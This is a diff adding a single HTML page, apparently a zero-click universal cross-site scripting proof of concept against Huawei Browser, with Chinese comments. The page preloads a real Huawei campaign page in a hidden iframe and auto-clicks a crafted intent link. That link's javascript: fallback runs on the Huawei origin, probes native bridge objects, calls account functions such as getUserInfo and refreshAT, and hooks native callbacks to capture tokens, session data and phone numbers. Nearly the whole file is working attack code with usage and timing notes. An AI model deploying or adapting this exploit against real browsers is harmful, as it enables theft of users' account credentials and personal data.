@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>加载中…</title>
+<link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn">
+<link rel="prefetch" href="https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html">
+<style>
+body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14px}
+#ver{position:fixed;top:8px;left:8px;background:#333;color:#0f0;padding:4px 10px;border-radius:4px;font-size:13px;font-family:monospace;font-weight:bold}
+#st{color:#888;font-size:12px}
+</style>
+</head>
+<body>
+<div id="ver">POC v4.0 单页零click</div>
+<div id="st">初始化…</div>
+<!-- 隐藏iframe预热：victim响应预取+renderer孵化（原始100%形态核心） -->
+<iframe src="https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html" style="width:1px;height:1px;opacity:0.05"></iframe>
+<p style="font-size:12px;color:#999">（若下方显示窗不足或自动触发失败，降级为手动单击下方链接）</p>
+<a id="go" href="#" style="font-size:22px">降级用：手动单击我</a>
+
+<script>
+'use strict';
+
+/* =====================================================================
+ * H-016 零click UXSS POC v4.0 —— 单页版（回归浏览器端侧.md原始100%形态）
+ *   v3.8-3.14双页复杂化失败教训：重型campaign页作victim被风暴饿死
+ *   (commit 5.8-10.2s) > 3s创建窗 = 结构性必败。
+ *   v4.0回归原始形态：轻量shell（campaign index.html≈700B）作victim
+ *   + iframe预热（响应预取+renderer孵化）+ auto-fire + 同步click重试
+ *   （cadence=D≈260-280ms，3s窗内~11发，loadFallBackUrl跨越commit）。
+ *   单文件 = 无hub、无梯次、无节流锁、payload无同步负担。
+ *   用法：浏览器"+"新开tab→粘贴本URL（3s内回车）→页面自动触发；
+ *   降级：直接单击下方链接（真手势永远有效）。
+ * ===================================================================== */
+
+var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html?sFrom=huaweibrowser&sdkVersion=60109323&app_type=60&viewsId=0&originPageId=173045019541867357';
+
+/* 胜出分支：feeds-drcn落地→环境枚举+invoke（AT/ST路径）+三通道exfil */
+function WIN_PAYLOAD() {
+  if (window.__P3_DONE) { return; }
+  window.__P3_DONE = 1;
+  var R = { proof: 'P3@' + 'v4.0' + ' ' + location.href };
+  try {
+    var prev = localStorage.getItem('p3r');
+    if (prev) { R.prev = prev.substring(0, 500); }
+  } catch (e0) { }
+  var out = '';
+  var KEYS = ['_hwbrNative', 'arkWeb', 'hwbrowser', 'INTERFACE_HOST',
+    'XL_Transcode_API', '_XL_Transcode_API_Bridge_',
+    'detectSimulatedClickRiskEnhanced', 'baizeWdk', 'pageMeta'];
+  for (var i = 0; i < KEYS.length; i++) {
+    try {
+      var v = window[KEYS[i]];
+      out += KEYS[i] + '=>' + typeof v;
+      if (v !== null && v !== undefined) {
+        try {
+          var names = Object.getOwnPropertyNames(v);
+          out += '[' + names.slice(0, 25).join(',') +
+            (names.length > 25 ? '+' + (names.length - 25) : '') + ']';
+        } catch (e2) { }
+      }
+      out += '\n';
+    } catch (e) { out += KEYS[i] + '=>ERR\n'; }
+  }
+  function exfil(tag, line) {
+    try {
+      R[tag] = line;
+      var dump = JSON.stringify(R).substring(0, 1600);
+      try { localStorage.setItem('p3r', dump); } catch (e) { }
+      try { document.title = 'P3-EXFIL:' + line.substring(0, 60); } catch (e) { }
+    } catch (e) { }
+  }
+  var JUICY = /token|access|session|ticket|phone|userId|expiresIn|"AT"|"ST"|hwtst/i;
+  function snif(id, ok, code, content) {
+    try {
+      var s = (typeof content === 'string') ? content : JSON.stringify(content);
+      if (s && s.length > 600) { s = s.substring(0, 600) + '...(' + s.length + ')'; }
+      var line = 'ok=' + ok + ' c=' + code + ' ' + s;
+      if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
+        window.__P3_X = 1;
+        exfil('x_' + id, line);
+        try { alert('[H-016 P3-EXFIL v4.0] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+      } else {
+        R['spy_' + id] = line;
+      }
+    } catch (e4) { }
+  }
+  document.title = 'P3-PWNED@' + location.host;
+  try {
+    if (window.hwbr && typeof window.hwbr.callbackFromNative === 'function') {
+      var orig = window.hwbr.callbackFromNative;
+      window.hwbr.callbackFromNative = function (id, ok, code, content, keep) {
+        snif(id, ok, code, content);
+        try { return orig.apply(this, arguments); } catch (e5) { }
+      };
+    } else {
+      window.hwbr = window.hwbr || {};
+      window.hwbr.callbackFromNative = function (id, ok, code, content) {
+        snif(id, ok, code, content);
+      };
+    }
+  } catch (e3) { R.spy = 'hwbr protected, skip'; }
+  function call(id, svc, act, args) {
+    try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
+    catch (e) { R[id] = 'ERR ' + e; }
+  }
+  call('ui', 'account', 'getUserInfo', []);
+  call('rat', 'account', 'refreshAT', []);
+  call('ph', 'browser', 'getPublicHttpHeader', []);
+  call('ci', 'browser', 'getClientInfo', []);
+  call('pl', 'app', 'getPluginList', []);
+  try {
+    R.hwbrowser_str = JSON.stringify(window.hwbrowser).substring(0, 800);
+  } catch (e6) {
+    try {
+      var hb = window.hwbrowser, ks = Object.keys(hb || {});
+      R.hwbrowser_keys = ks.join(',').substring(0, 400);
+    } catch (e7) { R.hwbrowser = 'ERR'; }
+  }
+  try { alert('[H-016 P3-WIN v4.0] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  setTimeout(function () {
+    try {
+      var dump = JSON.stringify(R, null, 1).substring(0, 1800);
+      try { localStorage.setItem('p3r', dump); } catch (e8) { }
+      alert('[H-016 P3-RESULT v4.0] ' + dump);
+    } catch (e) { }
+  }, 1000);
+}
+
+/* 失败分支：遥测+立即同步重发（原始形态：cadence=D≈260-280ms） */
+function RETRY_PAYLOAD() {
+  try {
+    var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
+    e.retries = (e.retries || 0) + 1;
+    localStorage.setItem('p3eng', JSON.stringify(e));
+  } catch (x0) { }
+  try {
+    var a = document.getElementById('go');
+    if (a) { a.click(); }
+  } catch (e) { }
+}
+
+/* ---------------- 引擎 ---------------- */
+var go = document.getElementById('go');
+
+function rebuildHref() {
+  try {
+    var js = "javascript:try{if(location.host.indexOf('feeds-drcn.cloud.huawei.com.cn')>-1){(" +
+      WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
+    go.href = 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
+      ';S.market_referrer=zzqx9k://warm;end';
+  } catch (e) { }
+}
+
+go.addEventListener('click', function () {
+  setTimeout(function () { location.href = TARGET; }, 0);
+});
+
+rebuildHref();
+try { localStorage.setItem('p3eng', JSON.stringify({ t0: Date.now(), fires: 1, retries: 0, ts: [performance.now() | 0], tnav: -1 })); } catch (e) { }
+
+var fire = performance.now() | 0;
+document.getElementById('st').textContent =
+  'auto-fire@' + fire + 'ms ' + new Date().toLocaleTimeString() +
+  (fire > 2700 ? '（窗不足：请关闭本tab新开tab重试）' : '（窗内，勿点击页面）');
+go.click();
+</script>
+</body>
+</html>
